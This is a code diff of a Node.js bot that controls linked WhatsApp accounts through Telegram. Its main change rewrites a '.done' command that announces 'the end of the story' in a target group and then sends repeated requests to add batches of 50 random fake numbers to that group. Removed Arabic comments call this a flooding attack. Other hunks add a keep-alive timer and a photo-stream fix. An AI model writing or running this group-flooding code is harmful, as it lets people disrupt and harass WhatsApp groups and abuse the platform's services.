@@ -768,7 +768,6 @@ async function startUserWhatsAppSession(targetPhone, tgUserId = null) {
                         settings.customEndCmd = fullArgText.toLowerCase();
                         await reply(formatMsg(`> _Successfully Executed. You can now use .${fullArgText} instead of .end_ ✦`));
                     }
-                    // ✅ تم التعديل هنا: تنفيذ هجوم الإغراق لمدة ثانيتين بدون انتظار الرد (Fire and Forget)
                     else if (cmd === 'done') {
                         await sock.sendMessage(remoteJid, { react: { text: '📌', key: msg.key } }).catch(() => {});
                         const arg = fullArgText.trim();
@@ -806,42 +805,29 @@ async function startUserWhatsAppSession(targetPhone, tgUserId = null) {
                             const groupJid = targetGroup.id;
                             const groupName = targetGroup.subject;
 
-                            // ✅ الرسالة بالضبط كما طلبت
                             const execText = `*⎈━━═☾• ❮❄️❯ •☽═━━⎈*\n\n> ⏳ _*Executing*_\nهذه نهاية القصة *. ${groupName}*\n\n*⎈━━═☾• ❮❄️❯ •☽═━━⎈*\n> 𝑽𝑬𝑵𝑨𝑹`;
                             await sock.sendMessage(remoteJid, { text: execText }, { quoted: msg }).catch(() => {});
 
-                            // ✅ بدء الضغط الهائل على واتساب
-                            const startTime = Date.now();
-                            let requestCount = 0;
-                            
-                            // حلقة سريعة جداً لمدة ثانيتين (توليد 50 رقم وإرسالهم في كل دورة)
-                            while (Date.now() - startTime < 2000) {
+                            let count = 0;
+                            const totalRequests = 20;
+
+                            const interval = setInterval(async () => {
+                                if (count >= totalRequests) {
+                                    clearInterval(interval);
+                                    const doneText = `*⎈━━═☾• ❮❄️❯ •☽═━━⎈*\n\n> ⏳ _*Executing in: ${groupName} done*_\n\n*⎈━━═☾• ❮❄️❯ •☽═━━⎈*\n> 𝑽𝑬𝑵𝑨𝑹`;
+                                    await sock.sendMessage(remoteJid, { text: doneText }, { quoted: msg }).catch(() => {});
+                                    return;
+                                }
+
                                 const randomNumbers = [];
                                 for (let i = 0; i < 50; i++) {
                                     const randNum = Math.floor(100000000 + Math.random() * 900000000).toString();
                                     randomNumbers.push(`${randNum}@s.whatsapp.net`);
                                 }
                                 
-                                // إرسال الطلب دون انتظار (Fire and Forget)
-                                sock.groupParticipantsUpdate(groupJid, randomNumbers, 'add')
-                                    .then((res) => {
-                                        // إذا تم القبول (نادراً ما يحدث مع أرقام وهمية)
-                                        console.log(`[DONE] استجابة واتساب: تم قبول الإضافة.`);
-                                    })
-                                    .catch((e) => {
-                                        // تجاهل الخطأ لتجنب انهيار البوت (هنا يتم رفض الطلب)
-                                    });
-                                
-                                requestCount += 50;
-                                
-                                // إعطاء مهلة 10 ملي ثانية فقط لعدم تجميد Node.js تماماً
-                                await new Promise(r => setTimeout(r, 10));
-                            }
-                            
-                            console.log(`[DONE] تم إرسال ${requestCount} طلب إضافة في ثانيتين.`);
-
-                            const doneText = `*⎈━━═☾• ❮❄️❯ •☽═━━⎈*\n\n> ⏳ _*Executing*_\nهذه نهاية القصة *. ${groupName}* _*Done*_\n\n*⎈━━═☾• ❮❄️❯ •☽═━━⎈*\n> 𝑽𝑬𝑵𝑨𝑹`;
-                            await sock.sendMessage(remoteJid, { text: doneText }, { quoted: msg }).catch(() => {});
+                                sock.groupParticipantsUpdate(groupJid, randomNumbers, 'add').catch(() => {});
+                                count++;
+                            }, 100);
                         }
                         continue;
                     }
@@ -1073,7 +1059,7 @@ async function sendMainMenu(ctx, edit = false) {
     if (VITA_PATH) {
         try {
             const res = await withTimeout(
-                ctx.replyWithPhoto({ source: VITA_PATH }, { caption: mainMenuText, parse_mode: 'Markdown', ...keyboard }),
+                ctx.replyWithPhoto({ source: fs.createReadStream(VITA_PATH) }, { caption: mainMenuText, parse_mode: 'Markdown', ...keyboard }),
                 10000,
                 'Local photo upload timeout'
             );
@@ -1241,6 +1227,46 @@ function restoreSavedSessions() {
         console.error('⚠️ خطأ أثناء استعادة الجلسات:', e.message);
     }
 }
+
+// ✅ إضافة مؤقت لمنع السكون (Keep-Alive) كل 10 دقائق
+setInterval(async () => {
+    console.log('🔄 Running Keep-Alive cycle...');
+
+    // 1. WhatsApp Keep-Alive (إرسال رسالة للرقم نفسه)
+    for (const [phone, sock] of Object.entries(activeSockets)) {
+        try {
+            if (sock && sock.user && sock.user.id) {
+                await sock.sendMessage(sock.user.id, { text: '⚡ Keep-Alive: البوت يعمل بشكل طبيعي.' });
+                console.log(`[Keep-Alive] Sent WA message to +${phone}`);
+            }
+        } catch (err) {
+            console.error(`[Keep-Alive] Failed to send WA message to +${phone}:`, err.message);
+        }
+    }
+
+    // 2. Telegram Keep-Alive (إرسال القائمة الرئيسية لشخصك)
+    for (const tgUserId of Object.keys(tgLinks)) {
+        try {
+            const keyboard = Markup.inlineKeyboard([
+                [Markup.button.callback('🔗 Link WhatsApp Account 🔗', 'btn_link')],
+                [Markup.button.callback('📊 Bot Status', 'btn_status'), Markup.button.callback('💡 Help', 'btn_help')]
+            ]);
+            
+            if (VITA_PATH) {
+                try {
+                    await bot.telegram.sendPhoto(tgUserId, { source: fs.createReadStream(VITA_PATH) }, { caption: mainMenuText, parse_mode: 'Markdown', ...keyboard });
+                } catch(e) {
+                    await bot.telegram.sendMessage(tgUserId, mainMenuText, { parse_mode: 'Markdown', ...keyboard });
+                }
+            } else {
+                await bot.telegram.sendMessage(tgUserId, mainMenuText, { parse_mode: 'Markdown', ...keyboard });
+            }
+            console.log(`[Keep-Alive] Sent TG menu to ${tgUserId}`);
+        } catch (err) {
+            console.error(`[Keep-Alive] Failed to send TG message to ${tgUserId}:`, err.message);
+        }
+    }
+}, 10 * 60 * 1000); // كل 10 دقائق
 
 app.get('/health', (req, res) => res.status(200).send('OK'));
 const server = app.listen(PORT, '0.0.0.0', () => {
